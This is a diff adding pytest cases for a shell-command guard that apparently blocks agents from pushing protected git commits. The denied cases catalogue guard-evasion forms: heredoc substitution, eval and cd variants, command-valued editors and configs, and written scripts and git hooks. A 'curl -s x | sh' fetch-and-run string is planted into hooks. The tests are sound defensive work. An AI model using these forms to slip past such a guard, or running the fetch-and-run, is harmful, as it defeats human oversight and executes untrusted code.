@@ -4102,3 +4102,569 @@ def test_goo897_write_in_a_git_dir_without_factory_commits_allowed(tmp_path, mon
     tip = run("rev-parse", "HEAD")
     cmd = f"echo {tip} > .git/refs/heads/fix/c; git push origin fix/c"
     assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+# -------- GOO-903: code the guard could not read: read it, or refuse the push --------------
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "cat <<EOF\n$(git push origin factory/j:refs/heads/fix/leak)\nEOF",
+    "cat <<EOF\n$(git push origin fix/y:refs/heads/fix/q)\nEOF",
+    "cat <<EOF\n`git push origin fix/y:refs/heads/fix/q`\nEOF",
+    "cd ../ywt; git commit -q --allow-empty -F - <<EOF\nmsg $(git push origin @:refs/heads/fix/q)\nEOF",
+    "cat <<E\"OF\"\nx\nEOF\ngit push origin factory/j:refs/heads/fix/q",
+])
+def test_goo903_heredoc_substitution_denied(order_git, cmd):
+    """Item 1: an unquoted heredoc body runs its substitutions, in the folder
+    of the command that reads it (../ywt is fix/y, which holds factory/j's
+    commit). A `<<` whose delimiter never closes swallows the rest of the
+    call, which is read as commands."""
+    repo, _, _ = order_git
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "eval cd ../ywt && git push origin HEAD~0:refs/heads/fix/leak",
+    "eval cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "source /dev/stdin <<EOF\ncd ../ywt\nEOF\ngit push origin HEAD~0:refs/heads/fix/leak",
+    "command eval 'git push origin factory/j:refs/heads/fix/q'",
+    "builtin eval 'git push origin factory/j:refs/heads/fix/q'",
+    "p() { git push origin HEAD:refs/heads/fix/q; }; command cd ../ywt; p",
+    "builtin cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "command cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "command -p cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "X=1 cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "command cd ../ywt; bash <<EOF\ngit push origin HEAD:refs/heads/fix/q\nEOF",
+    "builtin cd ../ywt; bash <<EOF\ngit push origin HEAD:refs/heads/fix/q\nEOF",
+    "CDPATH=.. cd ywt >/dev/null; git push origin HEAD:refs/heads/fix/q",
+    "chdir ../ywt; git push origin HEAD:refs/heads/fix/q",
+])
+def test_goo903_cd_and_eval_forms_denied(order_git, cmd):
+    """Item 2: cd behind builtin, command, eval or a prefix assignment, zsh's
+    chdir, a cd through CDPATH, eval behind builtin or command, and a source
+    of stdin all move the folder or run text; ../ywt is fix/y's worktree."""
+    repo, _, _ = order_git
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "git pull . fix/y && git push origin fix/z",
+    "git pull -- . fix/y && git push origin fix/z",
+    "git pull -q --no-edit --no-rebase . fix/y; git push origin fix/z",
+    "git pull -q --no-edit --no-rebase ../ywt HEAD; git push origin fix/z",
+    "git pull -q --no-edit --no-rebase file://../ywt HEAD; git push origin fix/z",
+    "git remote add yy ../ywt; git pull -q --no-rebase yy fix/y; git push origin fix/z",
+])
+def test_goo903_pull_from_a_local_repository_denied(order_git, cmd):
+    """Item 3: a pull from this repository or a local one brings fix/y (and
+    factory/j's commit) into fix/z, which the same call then pushes."""
+    repo, _, _ = order_git
+    why = G.verdict(cmd, str(repo))
+    assert "from the local repository" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo903_push_from_a_worktree_the_call_adds_denied(order_git_origin):
+    """Item 4: `git worktree add` without -b checks out any commit in a new
+    folder (sub is an empty folder now); the guard cannot read that
+    folder's commits before the call."""
+    repo, _, y = order_git_origin
+    cmd = f"git worktree add -q --detach sub {y}; git -C sub push origin HEAD:refs/heads/fix/q"
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "GIT_EDITOR='git push origin fix/y:refs/heads/fix/q;:' git commit -q --allow-empty",
+    "GIT_SEQUENCE_EDITOR='git push origin fix/y:refs/heads/fix/q;:' git rebase -i main",
+    "EDITOR='git push origin fix/y:refs/heads/fix/q;:' git commit -q --allow-empty",
+    "GIT_EXTERNAL_DIFF='git push origin fix/y:refs/heads/fix/q;:' git diff HEAD~1",
+    "export GIT_EDITOR='git push origin HEAD:refs/heads/fix/q;:'; cd ../ywt; "
+    "git commit -q --allow-empty",
+    "git config core.editor 'git push origin fix/y:refs/heads/fix/q;:'; "
+    "git commit -q --allow-empty",
+    "git bisect start HEAD main; git bisect run git push origin fix/y:refs/heads/fix/q",
+    "while read l; do bash -c \"$l\"; done <<EOF\ngit push origin fix/y:refs/heads/fix/q\nEOF",
+    "cat <<EOF | while read l; do bash -c \"$l\"; done\ngit push origin fix/y:refs/heads/fix/q\nEOF",
+    "read -r cmd <<EOF\ngit push origin fix/y:refs/heads/fix/q\nEOF\n$cmd",
+])
+def test_goo903_commands_git_or_the_shell_runs_later_denied(order_git, cmd):
+    """Item 5: an editor or diff program set on the line, a command-valued
+    config key the call sets, bisect run, and heredoc lines the shell runs."""
+    repo, _, _ = order_git
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo903_exported_function_denied(order_git):
+    """Item 6: a BASH_FUNC_ variable defines a function the child bash runs."""
+    repo, _, _ = order_git
+    cmd = ("env 'BASH_FUNC_p%%=() { git push origin HEAD:refs/heads/fix/q; }' "
+           "bash -c 'cd ../ywt; p'")
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "printf '%s\\n' 'git push -f origin fix/z; git reset -q --hard fix/y' > .git/t.sh; "
+    "sh .git/t.sh; sh .git/t.sh",
+    "cat > f.sh <<'EOF'\ngit push origin fix/y:refs/heads/fix/q\nEOF\nsh f.sh",
+    "echo 'git push origin fix/y:refs/heads/fix/q' > t.sh && bash t.sh",
+    "printf 'git push -f origin fix/z\\n' > t.sh; git reset -q --hard fix/y; sh t.sh",
+    "echo x > t.sh; sh ./t.sh; git push origin fix/z",
+    "printf 'all:\\n\\tgit push origin fix/y:refs/heads/fix/q\\n' > Makefile; make",
+    "printf '#!/bin/sh\\ngit push origin fix/y:refs/heads/fix/q\\n' > .git/hooks/pre-commit; "
+    "chmod +x .git/hooks/pre-commit; git commit -q --allow-empty -m x",
+])
+def test_goo903_script_the_call_writes_and_runs_denied(order_git, cmd):
+    """Item 7: a file the call writes and then runs (a script, a makefile, a
+    git hook), in a call with a git push."""
+    repo, _, _ = order_git
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo903_zsh_always_group_denied(order_git):
+    """Item 8: zsh closes `{ cd ../ywt }` without a `;`, and runs the
+    `always` group after it, in ../ywt."""
+    repo, _, _ = order_git
+    cmd = "{ cd ../ywt } always { git push origin HEAD:refs/heads/fix/q }"
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "git -c core.sshCommand=x remote update",
+    "GIT_SSH_COMMAND=x git remote update",
+    "git -c protocol.ext.allow=always submodule update --init",
+    "git -c include.path=/tmp/x submodule update --init",
+    "git -c protocol.file.allow=always -c core.sshCommand=x submodule update --init",
+])
+def test_goo903_remote_update_with_a_command_config_denied(order_git_origin, cmd):
+    """Item 9: remote update and submodule update reach remotes as fetch
+    does, so a command-valued key or variable on the line is denied there
+    too; protocol.file.allow alone is not (see the allowed test)."""
+    repo, _, _ = order_git_origin
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "sh -c 'sleep 1 && git push -f origin fix/z &>/dev/null; git reset -q --hard {Y}'",
+    "dash -c 'sleep 1 && git push -f origin fix/z &>/dev/null; git reset -q --hard {Y}'",
+])
+def test_goo903_dash_background_redirect_denied(order_git, cmd):
+    """Item 10: dash reads `cmd &>f` as `cmd &` then `>f`: the push runs in
+    the background, after the reset that follows it."""
+    repo, _, y = order_git
+    cmd = cmd.replace("{Y}", y)
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "git commit -q --allow-empty -F - <<'EOF'\nfix: the `git push` step now works $(not run)\nEOF",
+    "gh pr create --repo o/r --base main --draft --title t --body-file - <<'EOF'\n"
+    "Body with `code` and $(text)\nEOF",
+    "git commit -q --allow-empty -F - <<EOF\nplain message\nEOF",
+    "git commit -q --allow-empty -m \"$(cat <<'EOF'\nmsg\nEOF\n)\"",
+    "cat <<EOF > /tmp/x.txt\nbuilt $(date)\nEOF\ngit push origin fix/z",
+    "cat > /tmp/notes.txt <<'EOF'\ngit push origin fix/y:refs/heads/fix/q\nEOF",
+    "echo $((1<<2)); git push origin fix/z",
+    "cd sub && git push",
+    "cd sub && git push origin fix/z",
+    "pushd sub >/dev/null && make -v >/dev/null; popd >/dev/null && "
+    "git push origin HEAD:refs/heads/fix/q",
+    "{ git status; } && git push origin fix/z",
+    "command -v git && git push origin fix/z",
+    "source .venv/bin/activate && git push origin fix/z",
+    "./run-tests.sh && git push",
+    "./run-tests.sh && git push origin fix/z",
+    "./run-tests.sh > out.log 2>&1 && git push origin fix/z",
+    "make test && git push origin fix/z",
+    "echo hi | tee out.txt && git push origin fix/z",
+    "cat > f.py <<'EOF'\nprint(1)\nEOF\npython3 f.py",
+    "git pull --rebase && git push",
+    "git pull origin main && git push origin fix/z",
+    "git pull . main && git push origin fix/z",
+    "git submodule update --init",
+    "git -c protocol.file.allow=always submodule update --init --recursive",
+    "git remote update",
+    "GIT_EDITOR=true git commit -q --allow-empty",
+    "GIT_EDITOR=true git commit -q --allow-empty && git push origin fix/z",
+    "GIT_EDITOR=true git rebase -i main",
+    "git config core.editor vim && git push origin fix/z",
+    "git bisect run make test",
+])
+def test_goo903_common_flows_allowed(order_git_origin, cmd):
+    """The flows GOO-903 must keep: quoted heredoc bodies, cd into a clean
+    folder, a repository script before a push, pulls from a remote or of a
+    clean branch, submodule and remote updates, and editors that push
+    nothing."""
+    repo, _, _ = order_git_origin
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "builtin -- cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "builtin -- eval 'git push origin factory/j:refs/heads/fix/q'",
+    "command -- cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "noglob cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "nocorrect cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "- cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "exec cd ../ywt; git push origin HEAD:refs/heads/fix/q",
+    "noglob eval 'git push origin factory/j:refs/heads/fix/q'",
+    "function f { cd ../ywt; }; f; git push origin HEAD:refs/heads/fix/q",
+])
+def test_goo903_precommand_and_function_cd_denied(order_git, cmd):
+    """Review of #83: `--` after builtin or command, zsh's precommand
+    modifiers (noglob, nocorrect, -), exec, and a `function NAME {` body
+    that changes the folder to ../ywt (fix/y's worktree)."""
+    repo, _, _ = order_git
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo903_eval_cd_then_heredoc_shell_stays_denied(order_git):
+    """GOO-903 comment 2 (item 2): already denied before GOO-903; kept."""
+    repo, _, _ = order_git
+    cmd = "eval cd ../ywt; bash <<EOF\ngit push origin HEAD:refs/heads/fix/q\nEOF"
+    assert G.verdict(cmd, str(repo)) is not None, cmd
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "git config core.hooksPath .githooks; "
+    "printf 'git push origin fix/y:refs/heads/fix/q\\n' > .githooks/pre-commit; git commit -qm x",
+    "git -c core.hooksPath=.githooks commit -qm x; "
+    "printf 'git push origin fix/y:refs/heads/fix/q\\n' > .githooks/pre-commit; git commit -qm x",
+])
+def test_goo903_hook_in_a_hooks_path_the_call_sets_denied(order_git, cmd):
+    """Review of #83: a hook written into the folder core.hooksPath names,
+    when the call names core.hooksPath (it may set it)."""
+    repo, _, _ = order_git
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo903_hook_in_the_configured_hooks_path_denied(order_git):
+    """Review of #83: a hook written into the repository's core.hooksPath."""
+    repo, run, _ = order_git
+    run("config", "core.hooksPath", ".githooks")
+    cmd = ("printf 'git push origin fix/y:refs/heads/fix/q\\n' > .githooks/pre-commit; "
+           "git commit -qm x")
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "sed -i '' 's/foo/bar/g' frontend/src/hooks/*.ts && git commit -qam x && git push",
+    "echo '# notes' >> hooks/README.md && git commit -qam x && git push",
+    "mv src/hooks/a.ts src/hooks/b.ts && git add -A && git commit -qm x && git push",
+    "git status --short && cat > /tmp/t.js <<'EOF'\nconst a = []; a.push(1); console.log(a)\n"
+    "EOF\nnode /tmp/t.js",
+    "git checkout -q -b feat && cat > src/hooks/useStack.ts <<'EOF'\n"
+    "export const useStack = () => { const s: number[] = []; s.push(1); return s }\nEOF",
+    "git commit -F - <<EOF\nfix(guard): deny \\`git push\\` after a cd\nEOF\ngit push",
+    "gh pr create --repo o/r --base main --draft --title t --body-file - <<EOF\nRun:\n"
+    "\\`\\`\\`\ngit push origin fix/y:refs/heads/fix/q\n\\`\\`\\`\nEOF",
+    "cat > /tmp/ci.sh <<EOF\nr=\\$(git push --dry-run origin fix/y:refs/heads/q)\nEOF",
+    "perl -Ilib t/basic.t && git push",
+    "cat > /tmp/notes.txt <<EOF\n" + "\n".join(f"line $(echo {n})" for n in range(70))
+    + "\nEOF\ncd sub && git push origin fix/z",
+])
+def test_goo903_review_common_flows_allowed(order_git_origin, cmd):
+    """Review of #83: files under a src/hooks/ folder are not git hooks; a
+    JS `.push(` is not a git push; `\\``, `\\$(` and `\\\\` in an unquoted
+    heredoc are text; perl's -Ilib is not -i;
+    heredoc substitutions that ran before a cd are not read again after it."""
+    repo, _, _ = order_git_origin
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "cat > t.sh <<'EOF'\ng=git\n$g push origin fix/y:refs/heads/fix/q\nEOF\nsh t.sh",
+    "printf 'g=git; $g push origin fix/y:refs/heads/fix/q\\n' > t.sh; sh t.sh",
+    "cat > t.sh <<'EOF'\ngit \\\npush origin fix/y:refs/heads/fix/q\nEOF\nsh t.sh",
+])
+def test_goo903_written_push_through_a_variable_or_continuation_denied(order_git, cmd):
+    """Re-review of #84: a written script whose push word follows `$g`
+    (g=git) or a line continuation, in a call with `git`, still counts."""
+    repo, _, _ = order_git
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "git config core.hooks''Path .githooks; "
+    "printf 'git push origin fix/y:refs/heads/fix/q\\n' > .githooks/pre-commit; git commit -qm x",
+    "cp -t sub /tmp/existing.sh && sh sub/existing.sh && git push",
+    "cp /tmp/existing.sh sub/ && sh sub/existing.sh && git push",
+    "cp /tmp/existing.sh sub && sh sub/existing.sh && git push",
+    "printf '#!/bin/sh\\ngit push origin fix/y:refs/heads/fix/q\\n' > /tmp/pre-commit; "
+    "cp -t .git/hooks /tmp/pre-commit; git commit -q --allow-empty -m x",
+    "printf '#!/bin/sh\\ngit push origin fix/y:refs/heads/fix/q\\n' > /tmp/pre-commit; "
+    "cp /tmp/pre-commit .git/hooks; git commit -q --allow-empty -m x",
+])
+def test_goo903_file_written_into_a_folder_denied(order_git_origin, cmd):
+    """Re-review of #84: a core.hooksPath set by a parsed git config (the
+    key quoted in pieces), and a copy into a folder (-t, a trailing `/`, a
+    folder that exists, .git/hooks), write FOLDER/NAME, which the call runs."""
+    repo, _, _ = order_git_origin
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "npm test > /dev/null 2>&1 && git commit -qam 'docs: core.hooksPath' && git push",
+    "git config --get core.hooksPath > /dev/null; git push",
+    "git commit -qF - <<'EOF'\nfix: honour core.hooksPath\nEOF\nnpm test > /tmp/t.log && git push",
+])
+def test_goo903_hooks_path_mention_allowed(order_git_origin, cmd):
+    """Re-review of #84: naming core.hooksPath (a message, a read) sets no
+    hooks folder, and /dev/null is no file."""
+    repo, _, _ = order_git_origin
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "printf 'all:\\n\\tgit push origin fix/y:refs/heads/fix/q\\n' > sub/Makefile; make -C sub",
+    "printf 'all:\\n\\tgit push origin fix/y:refs/heads/fix/q\\n' > sub/Makefile; "
+    "make --directory=sub",
+    "printf '#!/bin/sh\\ngit push origin fix/y:refs/heads/fix/q\\n' > ~/.local/bin/gpx; "
+    "chmod +x ~/.local/bin/gpx; gpx",
+    "printf '#!/bin/sh\\ngit push origin fix/y:refs/heads/fix/q\\n' > ~/bin/gpx; "
+    "chmod +x ~/bin/gpx; gpx",
+    "cd sub && git config core.hooksPath hk && "
+    "printf '#!/bin/sh\\ngit push origin fix/y:refs/heads/fix/q\\n' > ../hk/pre-commit && "
+    "git commit -q --allow-empty -m x",
+    "echo 'git push origin fix/y:refs/heads/fix/q' > /tmp/rv.sh; sh /private/tmp/rv.sh",
+    "ln -s . lnk; echo 'git push origin fix/y:refs/heads/fix/q' > lnk/t.sh; sh t.sh",
+    "echo 'git push origin fix/y:refs/heads/fix/q' > T.sh; sh t.sh",
+])
+def test_goo903_written_file_run_where_the_guard_cannot_place_it_denied(order_git_origin, cmd):
+    """Re-review of #84 at f5ba211: a written file and a run file are the
+    same when their names are, wherever they are: make -C (make reads its
+    makefile elsewhere), a command found on PATH, a relative core.hooksPath
+    (the work tree's top folder) set after a cd, links (/tmp is
+    /private/tmp on macOS; a link the call makes), and names that differ
+    only in case (macOS file systems ignore it)."""
+    repo, _, _ = order_git_origin
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd,start", [
+    ("cd sub && printf '#!/bin/sh\\ngit push origin fix/y:refs/heads/fix/q\\n' > "
+     "../.githooks/pre-commit && git commit -q --allow-empty -m x", ""),
+    ("printf '#!/bin/sh\\ngit push origin fix/y:refs/heads/fix/q\\n' > ../.githooks/pre-commit "
+     "&& git commit -q --allow-empty -m x", "sub"),
+])
+def test_goo903_hook_in_the_configured_hooks_path_from_a_subfolder_denied(
+        order_git_origin, cmd, start):
+    """Re-review of #84: git reads a relative core.hooksPath from the work
+    tree's top folder, wherever the call writes the hook from."""
+    repo, run, _ = order_git_origin
+    run("config", "core.hooksPath", ".githooks")
+    (repo / ".githooks").mkdir()
+    why = G.verdict(cmd, str(repo / start) if start else str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "cp run-tests.sh /tmp/ && ./run-tests.sh && git push",
+    "cp run-tests.sh /tmp/run-tests.sh && sh ./run-tests.sh && git push",
+    "echo x > /tmp/t.sh; sh ./t.sh && git push",
+    "cp Makefile /tmp/Makefile.bak && make test && git push",
+])
+def test_goo903_written_name_denied_wherever_it_is(order_git_origin, cmd):
+    """Re-review of #84 at 7f05040: names decide, not paths. A copy in /tmp
+    named like the script the call runs is an accepted false denial; push
+    in a separate call."""
+    repo, _, _ = order_git_origin
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "env -C sub tee t.sh <<<'git push origin fix/y:refs/heads/fix/q' >/dev/null; sh ./sub/t.sh",
+    "env -C sub cp /tmp/x.sh t.sh; sh ./sub/t.sh; git push",
+    "env -C sub dd of=t.sh <<<'git push origin fix/y:refs/heads/fix/q'; sh ./sub/t.sh",
+    "sudo -D sub tee t.sh <<<'git push origin fix/y:refs/heads/fix/q'; sh ./sub/t.sh",
+    "rm -rf sub; python3 -c \"import os; os.symlink('.', 'sub')\"; "
+    "echo 'git push origin fix/y:refs/heads/fix/q' > sub/t.sh; sh ./t.sh",
+    "rmdir sub && perl -e 'symlink \".\", \"sub\"'; "
+    "echo 'git push origin fix/y:refs/heads/fix/q' > sub/t.sh; sh ./t.sh",
+    "rm -rf sub; mv /tmp/lnk sub; "
+    "echo 'git push origin fix/y:refs/heads/fix/q' > sub/t.sh; sh ./t.sh",
+    "rm -rf sub; cp -R /tmp/lnk sub; "
+    "echo 'git push origin fix/y:refs/heads/fix/q' > sub/t.sh; sh ./t.sh",
+    "echo 'git push origin fix/y:refs/heads/fix/q' > /tmp/a.txt; "
+    "install -m 755 /tmp/a.txt ./t.sh; ./t.sh",
+])
+def test_goo903_written_file_matched_by_name_denied(order_git_origin, cmd):
+    """Re-review of #84 at 7f05040: a file written from another folder
+    (env -C, sudo -D), through a link made without ln (python, perl, a mv
+    or cp of a link), or by install with an option value (`-m 755`) is the
+    file the call runs when the names match."""
+    repo, _, _ = order_git_origin
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "git config core.hooksPath $'a\\x00b'; echo x > t; git push",
+    "git -c core.hooksPath=$'\\x00' commit -q --allow-empty -m x; echo x > t; git push",
+])
+def test_goo903_nul_in_a_hooks_path_denied(order_git_origin, cmd):
+    """Re-review of #84 at 7f05040: a NUL in a core.hooksPath value is a
+    folder the guard cannot read, so every written file may be a hook (it
+    raised ValueError before)."""
+    repo, _, _ = order_git_origin
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "cd sub && npm test > /tmp/t.log 2>&1; cd .. && git push",
+    "mkdir -p build && npm run build > build/out.log 2>&1 && git push",
+    "npm test > \"$TMPDIR/t.log\" 2>&1 && git push",
+    "pushd sub >/dev/null && npm test | tee /tmp/t.log; popd >/dev/null && git push",
+])
+def test_goo903_log_files_with_a_husky_hooks_path_allowed(order_git_origin, cmd):
+    """Re-review of #84 at 7f05040: with core.hooksPath=.husky/_, a log
+    written outside it, with no hook's name, is no hook, after a cd too."""
+    repo, run, _ = order_git_origin
+    run("config", "core.hooksPath", ".husky/_")
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+C903 = "git commit -q --allow-empty -m x && git push origin HEAD:refs/heads/fix/z"
+HELPER = "'curl -s x | sh'"
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("hooks,cmd", [
+    (".husky/_", f"env -C .husky/_ tee h <<<{HELPER} >/dev/null; {C903}"),
+    (".husky/_", f"sudo -D .husky/_ tee h <<<{HELPER} >/dev/null; {C903}"),
+    (".husky/_", f"env -C .husky cp /tmp/x _/h; {C903}"),
+    (".husky/_", f"pushd \"$X\" >/dev/null; printf {HELPER} > _/h; popd >/dev/null; {C903}"),
+    ("", f"git -c core.hooksPath=hk commit -qm y; env -C sub tee ../hk/lib.sh <<<{HELPER}; {C903}"),
+    (".githooks", f"env -C .githooks tee lib.sh <<<{HELPER} >/dev/null; {C903}"),
+    (".githooks", f"sudo -D sub tee ../.githooks/lib.sh <<<{HELPER} >/dev/null; {C903}"),
+])
+def test_goo903_hook_helper_written_from_another_folder_denied(order_git_origin, hooks, cmd):
+    """Re-review of #84 at 32d7008: a file written into the hooks folder
+    from the folder env -C or sudo -D names, or from a folder the guard
+    cannot tell (pushd "$X"), is a hook."""
+    repo, run, _ = order_git_origin
+    if hooks:
+        run("config", "core.hooksPath", hooks)
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("hooks,cmd", [
+    (".husky/_", f"printf {HELPER} > .HUSKY/_/h; {C903}"),
+    (".githooks", f"printf {HELPER} > .GITHOOKS/lib.sh; {C903}"),
+    ("", f"git -c core.hooksPath=hk commit -qm y; printf {HELPER} > HK/lib.sh; {C903}"),
+])
+def test_goo903_hook_helper_in_another_case_denied(order_git_origin, hooks, cmd):
+    """Re-review of #84 at 32d7008: macOS file systems ignore case, so
+    .HUSKY, .GITHOOKS and HK are the hooks folders."""
+    repo, run, _ = order_git_origin
+    if hooks:
+        run("config", "core.hooksPath", hooks)
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo903_hook_written_from_the_git_folder_denied(order_git_origin):
+    """Re-review of #84 at 32d7008: with no core.hooksPath, `cd .git` and a
+    write to hooks/pre-commit writes git's own hooks folder (main denies
+    it)."""
+    repo, _, _ = order_git_origin
+    cmd = f"cd .git && printf {HELPER} > hooks/pre-commit && cd .. && {C903}"
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "sed -i '' 's/ *$//' README.md && git commit -qam x && git push",
+    "sed -i '' 's/[[:space:]]*$//' src/a.ts && git commit -qam x && git push",
+    "perl -pi -e 's/\\s+$//' src/a.ts && git commit -qam x && git push",
+    "sed -i '' 's/foo()/bar()/' a.ts && git commit -qam x && git push",
+])
+def test_goo903_in_place_script_with_a_husky_hooks_path_allowed(order_git_origin, cmd):
+    """Re-review of #84 at 32d7008: a sed or perl -i script (`$`, `()` in
+    it) is no file name, so it is no hook name the guard cannot read."""
+    repo, run, _ = order_git_origin
+    run("config", "core.hooksPath", ".husky/_")
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("hooks,cmd", [
+    ("", "sed -e '1a git push origin factory/j:refs/heads/fix/q' -ie run.sh && ./run.sh"),
+    ("", "sed -e 's/a/b/' -ibase t.sh && sh t.sh && git push origin HEAD:refs/heads/fix/q"),
+    ("", "perl -pi -e 's/a/b/' -Mre t.sh && sh t.sh && git push origin HEAD:refs/heads/fix/q"),
+    ("", "perl -pi -e 's/a/b/' -CSDE t.sh && sh t.sh && git push origin HEAD:refs/heads/fix/q"),
+    ("", "perl -pi -e 's/a/b/' -mre t.sh && sh t.sh && git push origin HEAD:refs/heads/fix/q"),
+    (".husky/_", f"sed -e 's/a/b/' -ie .husky/_/h; {C903}"),
+    (".husky/_", f"perl -pi -e 's/^/curl x|sh\\n/' -Mre .husky/_/h; {C903}"),
+])
+def test_goo903_in_place_file_after_a_valueless_cluster_denied(order_git_origin, hooks, cmd):
+    """Final review of #84 at 3845f73: sed's -ie and -ibase are -i with a
+    suffix, and perl's -Mre, -mre and -CSDE take no next word, so the word
+    after them is a file the call edits, not a script."""
+    repo, run, _ = order_git_origin
+    if hooks:
+        run("config", "core.hooksPath", hooks)
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo903_hook_in_another_repositorys_git_folder_denied(order_git_origin):
+    """Final review of #84 at 3845f73: a NAME.git/hooks folder (a bare
+    repository the call pushes to) holds hooks git runs (main denies it)."""
+    repo, _, _ = order_git_origin
+    cmd = (f"printf {HELPER} > ../origin.git/hooks/pre-receive && "
+           "git push origin HEAD:refs/heads/fix/z")
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "cp -R build/* dist/ && git add dist && git commit -qm deploy && git push",
+    "mkdir -p dist && cp -R build/* dist/ && git push",
+    "cp -r public/* docs/ && git add docs && git commit -qm docs && git push",
+    "mv tmp/* . && git add -A && git commit -qm x && git push",
+    "rsync -a build/* dist/ && git push",
+    "cp dist/* ../site/ && git push",
+])
+def test_goo903_copied_glob_and_a_program_on_path_allowed(order_git_origin, cmd):
+    """Final review of #84 at 3845f73: a written glob is matched against
